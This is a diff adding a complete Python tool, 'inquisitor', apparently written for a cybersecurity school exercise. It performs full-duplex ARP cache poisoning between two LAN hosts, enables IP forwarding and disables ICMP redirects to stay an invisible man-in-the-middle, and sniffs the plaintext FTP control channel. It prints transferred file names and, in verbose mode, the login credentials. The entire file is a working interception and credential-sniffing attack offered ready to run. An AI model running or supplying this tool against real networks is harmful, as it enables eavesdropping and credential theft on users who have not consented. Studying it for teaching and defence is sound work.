@@ -1,0 +1,431 @@
+#!/usr/bin/env python3
+"""inquisitor - ARP poisoning + FTP sniffing (Cybersecurity Piscine).
+
+Puts this machine in the middle of two hosts on the same LAN by poisoning
+their ARP caches (full duplex), so every packet between them flows through
+here. While the attack runs, the names of the files exchanged over FTP (the
+plaintext control channel, port 21) are printed in real time. With -v, every
+FTP line is printed, including the login.
+
+On Ctrl+C the real ARP mappings are restored before leaving.
+
+Only the standard library is used: raw AF_PACKET sockets, no scapy/libpcap.
+
+    inquisitor <IP-src> <MAC-src> <IP-target> <MAC-target>
+"""
+
+import argparse
+import fcntl
+import os
+import re
+import select
+import signal
+import socket
+import struct
+import sys
+import time
+
+# ---------------------------------------------------------------------------
+# Constants
+# ---------------------------------------------------------------------------
+
+VERSION = "inquisitor 1.0"
+
+ETH_P_ALL = 0x0003
+ETH_P_IP = 0x0800
+ETH_P_ARP = 0x0806
+
+ARP_REQUEST = 1
+ARP_REPLY = 2
+HTYPE_ETHERNET = 1
+
+REPOISON_EVERY = 2.0            # seconds between two rounds of poisoned replies
+RESTORE_ROUNDS = 5             # gratuitous replies sent to undo the poisoning
+
+FTP_PORT = 21                 # the FTP control channel: plaintext commands
+
+# ioctl numbers (see <linux/sockios.h>)
+SIOCGIFHWADDR = 0x8927
+SIOCGIFADDR = 0x8915
+SIOCGIFFLAGS = 0x8913
+IFF_UP = 0x1
+IFF_LOOPBACK = 0x8
+
+# FTP commands that carry a file or folder name (the "files exchanged")
+FTP_FILE_CMDS = {
+    "RETR": "download", "STOR": "upload", "STOU": "upload",
+    "APPE": "append", "DELE": "delete", "RNFR": "rename from",
+    "RNTO": "rename to", "MKD": "mkdir", "XMKD": "mkdir",
+    "RMD": "rmdir", "XRMD": "rmdir", "CWD": "cd", "XCWD": "cd",
+    "LIST": "list", "NLST": "list", "MLSD": "list", "SIZE": "size",
+    "MDTM": "mtime",
+}
+
+MAC_RE = re.compile(r"^([0-9a-fA-F]{2}:){5}[0-9a-fA-F]{2}$")
+
+
+class InquisitorError(Exception):
+    pass
+
+
+# ---------------------------------------------------------------------------
+# Validation and small helpers
+# ---------------------------------------------------------------------------
+
+def valid_ipv4(text):
+    """The textual IPv4 in canonical form, or raise. inet_pton rejects IPv6
+    and anything malformed ('1.2.3.4.5', '999.0.0.0', '::1', 'gw')."""
+    try:
+        packed = socket.inet_pton(socket.AF_INET, text)
+    except (OSError, ValueError):
+        raise InquisitorError(f"invalid IPv4 address: {text!r}")
+    return socket.inet_ntoa(packed)
+
+
+def valid_mac(text):
+    if not MAC_RE.match(text):
+        raise InquisitorError(f"invalid MAC address: {text!r}")
+    return text.lower()
+
+
+def mac_bytes(text):
+    return bytes(int(b, 16) for b in text.split(":"))
+
+
+def mac_str(raw):
+    return ":".join(f"{b:02x}" for b in raw)
+
+
+def ip_bytes(text):
+    return socket.inet_aton(text)
+
+
+# ---------------------------------------------------------------------------
+# The local network interface
+# ---------------------------------------------------------------------------
+
+def iface_mac(sock, name):
+    info = fcntl.ioctl(sock.fileno(), SIOCGIFHWADDR,
+                       struct.pack("256s", name.encode()))
+    return info[18:24]
+
+
+def iface_ipv4(sock, name):
+    try:
+        info = fcntl.ioctl(sock.fileno(), SIOCGIFADDR,
+                           struct.pack("256s", name.encode()))
+        return socket.inet_ntoa(info[20:24])
+    except OSError:
+        return None
+
+
+def iface_is_up(sock, name):
+    info = fcntl.ioctl(sock.fileno(), SIOCGIFFLAGS,
+                       struct.pack("256s", name.encode()))
+    flags = struct.unpack("H", info[16:18])[0]
+    return bool(flags & IFF_UP) and not (flags & IFF_LOOPBACK)
+
+
+def pick_interface(sock, requested):
+    """The interface to work on: the one asked for, or the first non-loopback
+    interface that is up and has an IPv4 address."""
+    names = [name for _, name in socket.if_nameindex()]
+    if requested:
+        if requested not in names:
+            raise InquisitorError(f"no such interface: {requested}")
+        return requested
+    for name in names:
+        try:
+            if iface_is_up(sock, name) and iface_ipv4(sock, name):
+                return name
+        except OSError:
+            continue
+    raise InquisitorError("no usable network interface found (use -i)")
+
+
+# ---------------------------------------------------------------------------
+# ARP
+# ---------------------------------------------------------------------------
+
+def arp_frame(eth_dst, eth_src, op, sha, spa, tha, tpa):
+    """One Ethernet frame carrying an ARP message."""
+    ethernet = eth_dst + eth_src + struct.pack("!H", ETH_P_ARP)
+    arp = struct.pack("!HHBBH", HTYPE_ETHERNET, ETH_P_IP, 6, 4, op)
+    arp += sha + spa + tha + tpa
+    return ethernet + arp
+
+
+class Poisoner:
+    """Tells the target that IP-src is at our MAC, and tells the source that
+    IP-target is at our MAC. Both caches now point at us: full duplex."""
+
+    def __init__(self, sock, my_mac, src_ip, src_mac, tgt_ip, tgt_mac):
+        self.sock = sock
+        self.my_mac = my_mac
+        self.src_ip, self.src_mac = ip_bytes(src_ip), mac_bytes(src_mac)
+        self.tgt_ip, self.tgt_mac = ip_bytes(tgt_ip), mac_bytes(tgt_mac)
+
+    def _send(self, eth_dst, eth_src, sha, spa, tha, tpa):
+        self.sock.send(arp_frame(eth_dst, eth_src, ARP_REPLY,
+                                 sha, spa, tha, tpa))
+
+    def poison(self):
+        # to the target: "IP-src is at my MAC"
+        self._send(self.tgt_mac, self.my_mac,
+                   self.my_mac, self.src_ip, self.tgt_mac, self.tgt_ip)
+        # to the source: "IP-target is at my MAC"
+        self._send(self.src_mac, self.my_mac,
+                   self.my_mac, self.tgt_ip, self.src_mac, self.src_ip)
+
+    def restore(self):
+        """Put the true mappings back, with the real MAC as the sender, so the
+        two hosts can talk directly again."""
+        for _ in range(RESTORE_ROUNDS):
+            self._send(self.tgt_mac, self.src_mac,
+                       self.src_mac, self.src_ip, self.tgt_mac, self.tgt_ip)
+            self._send(self.src_mac, self.tgt_mac,
+                       self.tgt_mac, self.tgt_ip, self.src_mac, self.src_ip)
+            time.sleep(0.2)
+
+
+# ---------------------------------------------------------------------------
+# IP forwarding (so the victims keep their connectivity: a transparent MITM)
+# ---------------------------------------------------------------------------
+
+class Forwarding:
+    """Enables ip_forward and disables ICMP redirects while the attack runs,
+    and restores the previous values on exit. Without forwarding the traffic
+    dies at us (a denial of service); with ICMP redirects the kernel would
+    tell the victim to bypass us."""
+
+    KNOBS = ("/proc/sys/net/ipv4/ip_forward",
+             "/proc/sys/net/ipv4/conf/all/send_redirects")
+
+    def __init__(self):
+        self.saved = {}
+
+    def enable(self):
+        for knob in self.KNOBS:
+            want = "1" if knob.endswith("ip_forward") else "0"
+            try:
+                with open(knob) as f:
+                    self.saved[knob] = f.read().strip()
+                with open(knob, "w") as f:
+                    f.write(want)
+            except OSError:
+                pass            # best effort: keep going even if not allowed
+
+    def restore(self):
+        for knob, value in self.saved.items():
+            try:
+                with open(knob, "w") as f:
+                    f.write(value)
+            except OSError:
+                pass
+
+
+# ---------------------------------------------------------------------------
+# FTP sniffing (parse the plaintext control channel)
+# ---------------------------------------------------------------------------
+
+class FtpSniffer:
+    """Reassembles the FTP control channel (TCP port 21) line by line and
+    reports the file names. With verbose, prints every line."""
+
+    def __init__(self, src_ip, tgt_ip, verbose):
+        self.ips = {src_ip, tgt_ip}       # only traffic between the two victims
+        self.verbose = verbose
+        self.buffers = {}                 # (sip, sport, dip, dport) -> bytes
+
+    def feed(self, frame):
+        line_src = self._parse(frame)
+        for who, line in line_src:
+            self._handle(who, line)
+
+    def _parse(self, frame):
+        """Yield (origin, line) for each complete FTP line in the frame."""
+        if len(frame) < 14:
+            return []
+        if struct.unpack("!H", frame[12:14])[0] != ETH_P_IP:
+            return []
+        ihl = (frame[14] & 0x0F) * 4
+        if frame[14 + 9] != socket.IPPROTO_TCP:
+            return []
+        sip = socket.inet_ntoa(frame[14 + 12:14 + 16])
+        dip = socket.inet_ntoa(frame[14 + 16:14 + 20])
+        # only the conversation between our two victims
+        if sip not in self.ips or dip not in self.ips:
+            return []
+        tcp = 14 + ihl
+        sport, dport = struct.unpack("!HH", frame[tcp:tcp + 4])
+        if FTP_PORT not in (sport, dport):
+            return []
+        data_off = (frame[tcp + 12] >> 4) * 4
+        payload = frame[tcp + data_off:]
+        if not payload:
+            return []
+        key = (sip, sport, dip, dport)
+        buf = self.buffers.get(key, b"") + payload
+        lines = []
+        while b"\n" in buf:
+            raw, buf = buf.split(b"\n", 1)
+            text = raw.rstrip(b"\r").decode("utf-8", "replace")
+            if text:
+                origin = "command" if dport == FTP_PORT else "reply"
+                lines.append((origin, text))
+        # keep the tail, but never let an unterminated line grow without bound
+        self.buffers[key] = buf[-4096:]
+        return lines
+
+    def _handle(self, origin, line):
+        if self.verbose:
+            arrow = "-->" if origin == "command" else "<--"
+            print(f"  {arrow} {printable(line)}", flush=True)
+        if origin != "command":
+            return
+        parts = line.split(" ", 1)
+        verb = parts[0].upper()
+        action = FTP_FILE_CMDS.get(verb)
+        if action and len(parts) > 1 and parts[1].strip():
+            name = printable(parts[1].strip())
+            print(f"[ftp] {action}: {name}", flush=True)
+        elif action:                      # LIST/NLST with no argument
+            print(f"[ftp] {action}: .", flush=True)
+
+
+def printable(text):
+    return "".join(c if c.isprintable() else "?" for c in text)
+
+
+# ---------------------------------------------------------------------------
+# Main loop
+# ---------------------------------------------------------------------------
+
+class Inquisitor:
+    def __init__(self, args):
+        self.args = args
+        self.running = True
+
+    def stop(self, signum, frame):
+        self.running = False
+
+    def run(self):
+        signal.signal(signal.SIGINT, self.stop)
+        signal.signal(signal.SIGTERM, self.stop)
+
+        # a socket just for the ioctl calls (interface MAC/IP/flags)
+        with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as ctl:
+            iface = pick_interface(ctl, self.args.interface)
+            my_mac = iface_mac(ctl, iface)
+            my_ip = iface_ipv4(ctl, iface)
+
+        if mac_bytes(self.args.src_mac) == my_mac or \
+           mac_bytes(self.args.tgt_mac) == my_mac:
+            raise InquisitorError("one of the given MACs is my own: "
+                                  "give the two victims' addresses, not mine")
+
+        send = socket.socket(socket.AF_PACKET, socket.SOCK_RAW)
+        send.bind((iface, 0))
+        sniff = socket.socket(socket.AF_PACKET, socket.SOCK_RAW,
+                              socket.htons(ETH_P_ALL))
+        sniff.bind((iface, 0))
+        sniff.setblocking(False)
+
+        poisoner = Poisoner(send, my_mac, self.args.src_ip, self.args.src_mac,
+                            self.args.tgt_ip, self.args.tgt_mac)
+        sniffer = FtpSniffer(self.args.src_ip, self.args.tgt_ip,
+                             self.args.verbose)
+        forwarding = Forwarding()
+        forwarding.enable()
+
+        print(f"inquisitor {VERSION.split()[1]} on {iface} "
+              f"({mac_str(my_mac)}, {my_ip})")
+        print(f"  poisoning {self.args.src_ip} ({self.args.src_mac}) "
+              f"<-> {self.args.tgt_ip} ({self.args.tgt_mac})")
+        print("  watching FTP file names" +
+              (" and all traffic (-v)" if self.args.verbose else "") +
+              "; Ctrl+C to stop and restore", flush=True)
+
+        next_poison = 0.0
+        try:
+            while self.running:
+                try:
+                    now = time.monotonic()
+                    if now >= next_poison:
+                        poisoner.poison()
+                        next_poison = now + REPOISON_EVERY
+                    ready, _, _ = select.select([sniff], [], [],
+                                                max(0.0, next_poison - now))
+                    if ready:
+                        self._drain(sniff, sniffer)
+                except InterruptedError:
+                    continue
+                except OSError as e:
+                    print(f"inquisitor: warning: {e}", file=sys.stderr,
+                          flush=True)
+        finally:
+            print("\ninquisitor: restoring ARP tables...", flush=True)
+            poisoner.restore()
+            forwarding.restore()
+            send.close()
+            sniff.close()
+            print("inquisitor: done.", flush=True)
+
+    @staticmethod
+    def _drain(sniff, sniffer):
+        """Read every frame waiting on the socket without blocking. Each
+        forwarded packet is seen twice (once arriving, once leaving as we relay
+        it): the outgoing copy is dropped so every line is reported once."""
+        for _ in range(256):
+            try:
+                frame, addr = sniff.recvfrom(65535)
+            except BlockingIOError:
+                return
+            if addr[2] == socket.PACKET_OUTGOING:
+                continue
+            try:
+                sniffer.feed(frame)
+            except Exception as e:          # never die on a malformed packet
+                print(f"inquisitor: warning: bad packet: {e}",
+                      file=sys.stderr, flush=True)
+
+
+def parse_args(argv):
+    parser = argparse.ArgumentParser(
+        prog="inquisitor",
+        description="ARP poisoning of two LAN hosts (full duplex) with live "
+                    "FTP file-name sniffing. Restores the ARP tables on exit.")
+    parser.add_argument("src_ip", metavar="IP-src", help="source (e.g. gateway/server) IPv4")
+    parser.add_argument("src_mac", metavar="MAC-src", help="source MAC")
+    parser.add_argument("tgt_ip", metavar="IP-target", help="target (victim) IPv4")
+    parser.add_argument("tgt_mac", metavar="MAC-target", help="target MAC")
+    parser.add_argument("-v", "--verbose", action="store_true",
+                        help="print every FTP line, including the login")
+    parser.add_argument("-i", "--interface", metavar="IFACE",
+                        help="network interface to use (default: autodetect)")
+    parser.add_argument("-V", "--version", action="version", version=VERSION)
+    args = parser.parse_args(argv)
+    args.src_ip = valid_ipv4(args.src_ip)
+    args.tgt_ip = valid_ipv4(args.tgt_ip)
+    args.src_mac = valid_mac(args.src_mac)
+    args.tgt_mac = valid_mac(args.tgt_mac)
+    if args.src_ip == args.tgt_ip:
+        raise InquisitorError("source and target are the same IP")
+    return args
+
+
+def main():
+    try:
+        args = parse_args(sys.argv[1:])
+        if os.geteuid() != 0:
+            raise InquisitorError("must be run as root (raw sockets)")
+        Inquisitor(args).run()
+    except InquisitorError as e:
+        print(f"inquisitor: {e}", file=sys.stderr)
+        sys.exit(1)
+    except KeyboardInterrupt:
+        sys.exit(130)
+
+
+if __name__ == "__main__":
+    main()
